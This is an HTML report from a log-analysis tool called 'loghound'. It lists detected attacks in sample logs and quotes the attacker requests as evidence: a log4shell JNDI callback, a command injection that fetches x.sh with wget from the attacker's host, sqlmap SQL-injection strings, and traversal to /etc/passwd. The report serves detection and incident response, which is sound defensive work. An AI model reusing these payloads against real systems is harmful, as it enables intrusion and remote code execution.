@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>loghound report</title><style>
+:root{--bg:#0f1419;--panel:#161d26;--line:#263241;--text:#e6edf3;--muted:#8b98a8;
+--critical:#ff4d6d;--high:#ff8c42;--medium:#f2c94c;--low:#4fc3f7;--info:#9aa5b1}
+*{box-sizing:border-box}
+body{margin:0;font:15px/1.5 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;background:var(--bg);color:var(--text)}
+main{max-width:1100px;margin:0 auto;padding:32px 20px 64px}
+h1{margin:0 0 4px;font-size:28px}h2{margin:36px 0 12px;font-size:19px}
+.muted{color:var(--muted)}
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(140px,1fr));gap:12px;margin-top:20px}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:14px 16px}
+.card b{display:block;font-size:26px}
+.card span{color:var(--muted);font-size:13px;text-transform:uppercase;letter-spacing:.04em}
+.finding{background:var(--panel);border:1px solid var(--line);border-left:4px solid var(--sev);
+border-radius:10px;padding:14px 18px;margin:12px 0}
+.finding h3{margin:0 0 6px;font-size:16px}
+.badge{display:inline-block;padding:1px 8px;border-radius:999px;font-size:12px;font-weight:700;
+text-transform:uppercase;background:var(--sev);color:#111;margin-right:8px;vertical-align:1px}
+.meta{color:var(--muted);font-size:13px;margin-top:6px}
+details{margin-top:8px}summary{cursor:pointer;color:var(--muted);font-size:13px}
+pre{background:#0b0f14;border:1px solid var(--line);border-radius:8px;padding:10px;overflow:auto;
+font:12px/1.5 ui-monospace,SFMono-Regular,Consolas,monospace;white-space:pre-wrap;word-break:break-all}
+table{width:100%;border-collapse:collapse;background:var(--panel);border:1px solid var(--line);
+border-radius:10px;overflow:hidden}
+th,td{text-align:left;padding:8px 12px;border-bottom:1px solid var(--line);font-size:14px}
+th{color:var(--muted);font-weight:600}
+tr:last-child td{border-bottom:0}
+code{font-family:ui-monospace,SFMono-Regular,Consolas,monospace}
+footer{margin-top:40px;color:var(--muted);font-size:13px}
+</style></head><body><main>
+<h1>loghound report</h1>
+<div class="muted">Generated 2026-12-22 19:40:29 UTC by loghound 0.1.0 &middot; logs from 2026-12-21 08:00:00 UTC to 2026-12-21 20:00:00 UTC</div>
+<div class="cards">
+<div class="card"><b>4,129</b><span>events</span></div>
+<div class="card"><b>24</b><span>findings</span></div>
+<div class="card" style="border-top:3px solid var(--critical)"><b>4</b><span>critical</span></div>
+<div class="card" style="border-top:3px solid var(--high)"><b>9</b><span>high</span></div>
+<div class="card" style="border-top:3px solid var(--medium)"><b>5</b><span>medium</span></div>
+<div class="card" style="border-top:3px solid var(--low)"><b>6</b><span>low</span></div>
+</div>
+<h2>Findings</h2>
+<section class="finding" style="--sev:var(--critical)">
+<h3><span class="badge">critical</span>Successful login from brute-forcing IP 203.0.113.45</h3>
+<div>203.0.113.45 logged in successfully as admin after 64 failed attempts. Treat the account as possibly compromised.</div>
+<div class="meta">rule <code>success_after_bruteforce</code> &middot; 1 events &middot; 2026-12-21 11:15:20 UTC &rarr; 2026-12-21 11:15:20 UTC</div>
+<details><summary>Evidence (1 lines)</summary><pre>samples/auth.log:135: Dec 21 11:15:20 bastion sshd[5013]: Accepted password for admin from 203.0.113.45 port 51122 ssh2</pre></details>
+</section>
+<section class="finding" style="--sev:var(--critical)">
+<h3><span class="badge">critical</span>Possible log4shell attempt from 192.0.2.150</h3>
+<div>2 requests matching the &#x27;log4shell&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 2 events &middot; 2026-12-21 12:44:06 UTC &rarr; 2026-12-21 12:44:08 UTC</div>
+<details><summary>Evidence (2 lines)</summary><pre>samples/access.log:1152: 192.0.2.150 - - [21/Dec/2026:12:44:06 +0000] &quot;GET / HTTP/1.1&quot; 404 193 &quot;-&quot; &quot;${jndi:ldap://192.0.2.150:1389/a}&quot;
+samples/access.log:1153: 192.0.2.150 - - [21/Dec/2026:12:44:08 +0000] &quot;GET /?x=%24%7Bjndi%3Aldap%3A%2F%2F192.0.2.150%2Fa%7D HTTP/1.1&quot; 404 223 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--critical)">
+<h3><span class="badge">critical</span>Possible command injection attempt from 192.0.2.150</h3>
+<div>1 request matching the &#x27;command injection&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 1 events &middot; 2026-12-21 12:44:23 UTC &rarr; 2026-12-21 12:44:23 UTC</div>
+<details><summary>Evidence (1 lines)</summary><pre>samples/access.log:1159: 192.0.2.150 - - [21/Dec/2026:12:44:23 +0000] &quot;GET /cgi-bin/luci/;stok=/locale?form=country&amp;cmd=;wget%20http://192.0.2.150/x.sh HTTP/1.1&quot; 404 453 &quot;-&quot; &quot;Mozilla/5.0&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--critical)">
+<h3><span class="badge">critical</span>Successful login from brute-forcing IP 198.51.100.77</h3>
+<div>198.51.100.77 logged in successfully as carol after 18 failed attempts. Treat the account as possibly compromised.</div>
+<div class="meta">rule <code>success_after_bruteforce</code> &middot; 1 events &middot; 2026-12-21 15:11:31 UTC &rarr; 2026-12-21 15:11:31 UTC</div>
+<details><summary>Evidence (1 lines)</summary><pre>samples/app.jsonl:534: {&quot;timestamp&quot;:&quot;2026-12-21T15:11:31.026Z&quot;,&quot;level&quot;:&quot;info&quot;,&quot;service&quot;:&quot;auth&quot;,&quot;event&quot;:&quot;login_success&quot;,&quot;user&quot;:&quot;carol&quot;,&quot;client_ip&quot;:&quot;198.51.100.77&quot;}</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Suspicious user agent (directory brute forcer) from 203.0.113.10</h3>
+<div>120 requests with a user agent matching &#x27;directory brute forcer&#x27;: gobuster/3.6.</div>
+<div class="meta">rule <code>suspicious_user_agent</code> &middot; 120 events &middot; 2026-12-21 09:30:00 UTC &rarr; 2026-12-21 09:30:22 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:314: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /admin.bak HTTP/1.1&quot; 404 368 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:315: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /backup.bak HTTP/1.1&quot; 404 313 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:316: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /old.php HTTP/1.1&quot; 404 282 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:317: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /test.zip HTTP/1.1&quot; 404 283 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:318: 203.0.113.10 - - [21/Dec/2026:09:30:01 +0000] &quot;GET /dev HTTP/1.1&quot; 404 174 &quot;-&quot; &quot;gobuster/3.6&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Possible sql injection attempt from 203.0.113.66</h3>
+<div>24 requests matching the &#x27;sql injection&#x27; pattern. Some were answered with 200: check whether they succeeded.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 24 events &middot; 2026-12-21 10:05:02 UTC &rarr; 2026-12-21 10:05:56 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:558: 203.0.113.66 - - [21/Dec/2026:10:05:02 +0000] &quot;GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1&quot; 500 278 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:559: 203.0.113.66 - - [21/Dec/2026:10:05:05 +0000] &quot;GET /api/products?id=1%20AND%20SLEEP(5) HTTP/1.1&quot; 200 39215 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:560: 203.0.113.66 - - [21/Dec/2026:10:05:07 +0000] &quot;GET /api/products?id=1%27%20OR%20%271%27%3D%271 HTTP/1.1&quot; 200 3920 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:561: 203.0.113.66 - - [21/Dec/2026:10:05:08 +0000] &quot;GET /api/products?id=1%27%29%20AND%20BENCHMARK(5000000%2CMD5(1))-- HTTP/1.1&quot; 200 14803 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:562: 203.0.113.66 - - [21/Dec/2026:10:05:12 +0000] &quot;GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1&quot; 200 30122 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Suspicious user agent (sqlmap) from 203.0.113.66</h3>
+<div>24 requests with a user agent matching &#x27;sqlmap&#x27;: sqlmap/1.8.11#stable (https://sqlmap.org).</div>
+<div class="meta">rule <code>suspicious_user_agent</code> &middot; 24 events &middot; 2026-12-21 10:05:02 UTC &rarr; 2026-12-21 10:05:56 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:558: 203.0.113.66 - - [21/Dec/2026:10:05:02 +0000] &quot;GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1&quot; 500 278 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:559: 203.0.113.66 - - [21/Dec/2026:10:05:05 +0000] &quot;GET /api/products?id=1%20AND%20SLEEP(5) HTTP/1.1&quot; 200 39215 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:560: 203.0.113.66 - - [21/Dec/2026:10:05:07 +0000] &quot;GET /api/products?id=1%27%20OR%20%271%27%3D%271 HTTP/1.1&quot; 200 3920 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:561: 203.0.113.66 - - [21/Dec/2026:10:05:08 +0000] &quot;GET /api/products?id=1%27%29%20AND%20BENCHMARK(5000000%2CMD5(1))-- HTTP/1.1&quot; 200 14803 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;
+samples/access.log:562: 203.0.113.66 - - [21/Dec/2026:10:05:12 +0000] &quot;GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1&quot; 200 30122 &quot;-&quot; &quot;sqlmap/1.8.11#stable (https://sqlmap.org)&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Brute-force login attempts from 203.0.113.45</h3>
+<div>64 failed logins, up to 64 within 300s (threshold 5). Targeted: admin, ubuntu, root.</div>
+<div class="meta">rule <code>brute_force</code> &middot; 64 events &middot; 2026-12-21 11:12:02 UTC &rarr; 2026-12-21 11:15:17 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/auth.log:70: Dec 21 11:12:02 bastion sshd[4747]: Failed password for admin from 203.0.113.45 port 38050 ssh2
+samples/auth.log:71: Dec 21 11:12:06 bastion sshd[4749]: Failed password for admin from 203.0.113.45 port 58505 ssh2
+samples/auth.log:72: Dec 21 11:12:09 bastion sshd[4750]: Failed password for admin from 203.0.113.45 port 58220 ssh2
+samples/auth.log:73: Dec 21 11:12:13 bastion sshd[4755]: Failed password for root from 203.0.113.45 port 58737 ssh2
+samples/auth.log:74: Dec 21 11:12:15 bastion sshd[4758]: Failed password for root from 203.0.113.45 port 44960 ssh2</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Possible path traversal attempt from 192.0.2.150</h3>
+<div>2 requests matching the &#x27;path traversal&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 2 events &middot; 2026-12-21 12:44:15 UTC &rarr; 2026-12-21 12:44:17 UTC</div>
+<details><summary>Evidence (2 lines)</summary><pre>samples/access.log:1157: 192.0.2.150 - - [21/Dec/2026:12:44:15 +0000] &quot;GET /static/..%2f..%2f..%2fetc/passwd HTTP/1.1&quot; 404 43 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;
+samples/access.log:1158: 192.0.2.150 - - [21/Dec/2026:12:44:17 +0000] &quot;GET /download?file=../../../../etc/passwd HTTP/1.1&quot; 404 327 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Port scan from 203.0.113.200</h3>
+<div>120 distinct destination ports, up to 120 within 60s (threshold 15). Ports: 50, 209, 276, 284, 305, 524, 570, 878, 958, 1136, 1249, 1286 ….</div>
+<div class="meta">rule <code>port_scan</code> &middot; 120 events &middot; 2026-12-21 13:30:00 UTC &rarr; 2026-12-21 13:30:13 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/app.jsonl:312: {&quot;ts&quot;:1797859800063,&quot;event&quot;:{&quot;action&quot;:&quot;connection_blocked&quot;},&quot;source&quot;:{&quot;ip&quot;:&quot;203.0.113.200&quot;},&quot;destination&quot;:{&quot;port&quot;:2554},&quot;log&quot;:{&quot;level&quot;:&quot;notice&quot;}}
+samples/app.jsonl:313: {&quot;ts&quot;:1797859800155,&quot;event&quot;:{&quot;action&quot;:&quot;connection_blocked&quot;},&quot;source&quot;:{&quot;ip&quot;:&quot;203.0.113.200&quot;},&quot;destination&quot;:{&quot;port&quot;:2887},&quot;log&quot;:{&quot;level&quot;:&quot;notice&quot;}}
+samples/app.jsonl:314: {&quot;ts&quot;:1797859800247,&quot;event&quot;:{&quot;action&quot;:&quot;connection_blocked&quot;},&quot;source&quot;:{&quot;ip&quot;:&quot;203.0.113.200&quot;},&quot;destination&quot;:{&quot;port&quot;:3912},&quot;log&quot;:{&quot;level&quot;:&quot;notice&quot;}}
+samples/app.jsonl:315: {&quot;ts&quot;:1797859800368,&quot;event&quot;:{&quot;action&quot;:&quot;connection_blocked&quot;},&quot;source&quot;:{&quot;ip&quot;:&quot;203.0.113.200&quot;},&quot;destination&quot;:{&quot;port&quot;:8043},&quot;log&quot;:{&quot;level&quot;:&quot;notice&quot;}}
+samples/app.jsonl:316: {&quot;ts&quot;:1797859800470,&quot;event&quot;:{&quot;action&quot;:&quot;connection_blocked&quot;},&quot;source&quot;:{&quot;ip&quot;:&quot;203.0.113.200&quot;},&quot;destination&quot;:{&quot;port&quot;:7456},&quot;log&quot;:{&quot;level&quot;:&quot;notice&quot;}}</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Brute-force login attempts from 198.51.100.23</h3>
+<div>45 failed logins, up to 32 within 300s (threshold 5). Targeted: deploy, oracle, ftp, ansible, support.</div>
+<div class="meta">rule <code>brute_force</code> &middot; 45 events &middot; 2026-12-21 14:40:07 UTC &rarr; 2026-12-21 14:47:26 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/auth.log:203: Dec 21 14:40:07 bastion sshd[5022]: Failed password for invalid user ansible from 198.51.100.23 port 31776 ssh2
+samples/auth.log:205: Dec 21 14:40:12 bastion sshd[5027]: Failed password for invalid user support from 198.51.100.23 port 46411 ssh2
+samples/auth.log:207: Dec 21 14:40:18 bastion sshd[5035]: Failed password for invalid user oracle from 198.51.100.23 port 42717 ssh2
+samples/auth.log:209: Dec 21 14:40:27 bastion sshd[5047]: Failed password for invalid user www-data from 198.51.100.23 port 38487 ssh2
+samples/auth.log:211: Dec 21 14:40:35 bastion sshd[5050]: Failed password for invalid user ftp from 198.51.100.23 port 45178 ssh2</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Brute-force login attempts from 198.51.100.77</h3>
+<div>18 failed logins, up to 18 within 300s (threshold 5). Targeted: carol, erin, bob.</div>
+<div class="meta">rule <code>brute_force</code> &middot; 18 events &middot; 2026-12-21 15:10:07 UTC &rarr; 2026-12-21 15:11:27 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/app.jsonl:513: {&quot;timestamp&quot;:&quot;2026-12-21T15:10:07.489Z&quot;,&quot;level&quot;:&quot;warning&quot;,&quot;service&quot;:&quot;auth&quot;,&quot;event&quot;:&quot;login_failed&quot;,&quot;user&quot;:&quot;bob&quot;,&quot;client_ip&quot;:&quot;198.51.100.77&quot;,&quot;reason&quot;:&quot;bad_password&quot;}
+samples/app.jsonl:514: {&quot;timestamp&quot;:&quot;2026-12-21T15:10:09.562Z&quot;,&quot;level&quot;:&quot;warning&quot;,&quot;service&quot;:&quot;auth&quot;,&quot;event&quot;:&quot;login_failed&quot;,&quot;user&quot;:&quot;carol&quot;,&quot;client_ip&quot;:&quot;198.51.100.77&quot;,&quot;reason&quot;:&quot;bad_password&quot;}
+samples/app.jsonl:515: {&quot;timestamp&quot;:&quot;2026-12-21T15:10:13.617Z&quot;,&quot;level&quot;:&quot;warning&quot;,&quot;service&quot;:&quot;auth&quot;,&quot;event&quot;:&quot;login_failed&quot;,&quot;user&quot;:&quot;carol&quot;,&quot;client_ip&quot;:&quot;198.51.100.77&quot;,&quot;reason&quot;:&quot;bad_password&quot;}
+samples/app.jsonl:517: {&quot;timestamp&quot;:&quot;2026-12-21T15:10:20.200Z&quot;,&quot;level&quot;:&quot;warning&quot;,&quot;service&quot;:&quot;auth&quot;,&quot;event&quot;:&quot;login_failed&quot;,&quot;user&quot;:&quot;erin&quot;,&quot;client_ip&quot;:&quot;198.51.100.77&quot;,&quot;reason&quot;:&quot;bad_password&quot;}
+samples/app.jsonl:518: {&quot;timestamp&quot;:&quot;2026-12-21T15:10:26.109Z&quot;,&quot;level&quot;:&quot;warning&quot;,&quot;service&quot;:&quot;auth&quot;,&quot;event&quot;:&quot;login_failed&quot;,&quot;user&quot;:&quot;bob&quot;,&quot;client_ip&quot;:&quot;198.51.100.77&quot;,&quot;reason&quot;:&quot;bad_password&quot;}</pre></details>
+</section>
+<section class="finding" style="--sev:var(--high)">
+<h3><span class="badge">high</span>Brute-force login attempts from 198.51.100.99</h3>
+<div>40 failed logins, up to 40 within 300s (threshold 5). Targeted: unknown accounts.</div>
+<div class="meta">rule <code>brute_force</code> &middot; 40 events &middot; 2026-12-21 16:02:02 UTC &rarr; 2026-12-21 16:03:15 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:1931: 198.51.100.99 - - [21/Dec/2026:16:02:02 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 401 506 &quot;-&quot; &quot;Mozilla/5.0 (compatible; WPBot/1.0)&quot;
+samples/access.log:1932: 198.51.100.99 - - [21/Dec/2026:16:02:05 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 401 31 &quot;-&quot; &quot;Mozilla/5.0 (compatible; WPBot/1.0)&quot;
+samples/access.log:1933: 198.51.100.99 - - [21/Dec/2026:16:02:06 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 401 391 &quot;-&quot; &quot;Mozilla/5.0 (compatible; WPBot/1.0)&quot;
+samples/access.log:1934: 198.51.100.99 - - [21/Dec/2026:16:02:09 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 401 19 &quot;-&quot; &quot;Mozilla/5.0 (compatible; WPBot/1.0)&quot;
+samples/access.log:1935: 198.51.100.99 - - [21/Dec/2026:16:02:10 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 401 346 &quot;-&quot; &quot;Mozilla/5.0 (compatible; WPBot/1.0)&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--medium)">
+<h3><span class="badge">medium</span>Web path scan from 203.0.113.10</h3>
+<div>83 distinct paths answered with 404, up to 83 within 60s (threshold 20).</div>
+<div class="meta">rule <code>path_scan</code> &middot; 120 events &middot; 2026-12-21 09:30:00 UTC &rarr; 2026-12-21 09:30:22 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:314: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /admin.bak HTTP/1.1&quot; 404 368 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:315: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /backup.bak HTTP/1.1&quot; 404 313 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:316: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /old.php HTTP/1.1&quot; 404 282 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:317: 203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] &quot;GET /test.zip HTTP/1.1&quot; 404 283 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:318: 203.0.113.10 - - [21/Dec/2026:09:30:01 +0000] &quot;GET /dev HTTP/1.1&quot; 404 174 &quot;-&quot; &quot;gobuster/3.6&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--medium)">
+<h3><span class="badge">medium</span>Possible sensitive file probe attempt from 203.0.113.10</h3>
+<div>4 requests matching the &#x27;sensitive file probe&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 4 events &middot; 2026-12-21 09:30:03 UTC &rarr; 2026-12-21 09:30:20 UTC</div>
+<details><summary>Evidence (4 lines)</summary><pre>samples/access.log:333: 203.0.113.10 - - [21/Dec/2026:09:30:03 +0000] &quot;GET /.git/HEAD HTTP/1.1&quot; 404 247 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:363: 203.0.113.10 - - [21/Dec/2026:09:30:08 +0000] &quot;GET /.git/HEAD.bak HTTP/1.1&quot; 404 81 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:394: 203.0.113.10 - - [21/Dec/2026:09:30:15 +0000] &quot;GET /.git/HEAD HTTP/1.1&quot; 404 431 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:424: 203.0.113.10 - - [21/Dec/2026:09:30:20 +0000] &quot;GET /.git/HEAD.php HTTP/1.1&quot; 404 491 &quot;-&quot; &quot;gobuster/3.6&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--medium)">
+<h3><span class="badge">medium</span>Possible sensitive file probe attempt from 192.0.2.150</h3>
+<div>4 requests matching the &#x27;sensitive file probe&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 4 events &middot; 2026-12-21 12:44:10 UTC &rarr; 2026-12-21 12:44:17 UTC</div>
+<details><summary>Evidence (4 lines)</summary><pre>samples/access.log:1155: 192.0.2.150 - - [21/Dec/2026:12:44:10 +0000] &quot;GET /.env HTTP/1.1&quot; 404 538 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;
+samples/access.log:1156: 192.0.2.150 - - [21/Dec/2026:12:44:13 +0000] &quot;GET /.git/config HTTP/1.1&quot; 404 414 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;
+samples/access.log:1157: 192.0.2.150 - - [21/Dec/2026:12:44:15 +0000] &quot;GET /static/..%2f..%2f..%2fetc/passwd HTTP/1.1&quot; 404 43 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;
+samples/access.log:1158: 192.0.2.150 - - [21/Dec/2026:12:44:17 +0000] &quot;GET /download?file=../../../../etc/passwd HTTP/1.1&quot; 404 327 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--medium)">
+<h3><span class="badge">medium</span>Username enumeration from 198.51.100.23</h3>
+<div>17 different non-existent user names tried, e.g. deploy, oracle, ftp, ansible, support, www-data.</div>
+<div class="meta">rule <code>user_enumeration</code> &middot; 90 events &middot; 2026-12-21 14:40:06 UTC &rarr; 2026-12-21 14:47:26 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/auth.log:202: Dec 21 14:40:06 bastion sshd[5018]: Invalid user ansible from 198.51.100.23 port 31776
+samples/auth.log:203: Dec 21 14:40:07 bastion sshd[5022]: Failed password for invalid user ansible from 198.51.100.23 port 31776 ssh2
+samples/auth.log:204: Dec 21 14:40:11 bastion sshd[5023]: Invalid user support from 198.51.100.23 port 46411
+samples/auth.log:205: Dec 21 14:40:12 bastion sshd[5027]: Failed password for invalid user support from 198.51.100.23 port 46411 ssh2
+samples/auth.log:206: Dec 21 14:40:17 bastion sshd[5029]: Invalid user oracle from 198.51.100.23 port 42717</pre></details>
+</section>
+<section class="finding" style="--sev:var(--medium)">
+<h3><span class="badge">medium</span>Error spike: 200 errors in 240s</h3>
+<div>Up to 56 errors per 60s against a typical 0. Most common: 503 x128, 502 x37, 500 x35.</div>
+<div class="meta">rule <code>error_spike</code> &middot; 200 events &middot; 2026-12-21 18:15:00 UTC &rarr; 2026-12-21 18:18:57 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:2474: 10.0.204.2 - - [21/Dec/2026:18:15:00 +0000] &quot;POST /api/checkout HTTP/1.1&quot; 502 110 &quot;-&quot; &quot;Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148&quot;
+samples/access.log:2475: 10.3.250.53 - - [21/Dec/2026:18:15:00 +0000] &quot;POST /api/checkout HTTP/1.1&quot; 500 92 &quot;-&quot; &quot;Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0&quot;
+samples/access.log:2476: 10.2.104.202 - - [21/Dec/2026:18:15:01 +0000] &quot;POST /api/checkout HTTP/1.1&quot; 503 394 &quot;-&quot; &quot;Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148&quot;
+samples/access.log:2477: 10.1.226.250 - - [21/Dec/2026:18:15:01 +0000] &quot;POST /api/checkout HTTP/1.1&quot; 503 77 &quot;-&quot; &quot;Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148&quot;
+samples/access.log:2479: 10.1.95.104 - - [21/Dec/2026:18:15:02 +0000] &quot;POST /api/checkout HTTP/1.1&quot; 500 563 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--low)">
+<h3><span class="badge">low</span>Suspicious user agent (scripted client) from 10.0.0.5</h3>
+<div>144 requests with a user agent matching &#x27;scripted client&#x27;: python-requests/2.32.3.</div>
+<div class="meta">rule <code>suspicious_user_agent</code> &middot; 144 events &middot; 2026-12-21 08:00:00 UTC &rarr; 2026-12-21 19:55:00 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:1: 10.0.0.5 - - [21/Dec/2026:08:00:00 +0000] &quot;GET /healthz HTTP/1.1&quot; 200 17 &quot;-&quot; &quot;python-requests/2.32.3&quot;
+samples/access.log:21: 10.0.0.5 - - [21/Dec/2026:08:05:00 +0000] &quot;GET /healthz HTTP/1.1&quot; 200 17 &quot;-&quot; &quot;python-requests/2.32.3&quot;
+samples/access.log:39: 10.0.0.5 - - [21/Dec/2026:08:10:00 +0000] &quot;GET /healthz HTTP/1.1&quot; 200 17 &quot;-&quot; &quot;python-requests/2.32.3&quot;
+samples/access.log:57: 10.0.0.5 - - [21/Dec/2026:08:15:00 +0000] &quot;GET /healthz HTTP/1.1&quot; 200 17 &quot;-&quot; &quot;python-requests/2.32.3&quot;
+samples/access.log:73: 10.0.0.5 - - [21/Dec/2026:08:20:00 +0000] &quot;GET /healthz HTTP/1.1&quot; 200 17 &quot;-&quot; &quot;python-requests/2.32.3&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--low)">
+<h3><span class="badge">low</span>Possible admin panel probe attempt from 203.0.113.10</h3>
+<div>4 requests matching the &#x27;admin panel probe&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 4 events &middot; 2026-12-21 09:30:02 UTC &rarr; 2026-12-21 09:30:19 UTC</div>
+<details><summary>Evidence (4 lines)</summary><pre>samples/access.log:329: 203.0.113.10 - - [21/Dec/2026:09:30:02 +0000] &quot;GET /phpmyadmin HTTP/1.1&quot; 404 192 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:359: 203.0.113.10 - - [21/Dec/2026:09:30:08 +0000] &quot;GET /phpmyadmin.php HTTP/1.1&quot; 404 176 &quot;-&quot; &quot;gobuster/3.6&quot;
+samples/access.log:390: 203.0.113.10 - - [21/Dec/2026:09:30:14 +0000] &quot;GET /phpmyadmin.zip HTTP/1.1&quot; 404 485 &quot;-&quot; &quot;gobuster/3.6&quot;
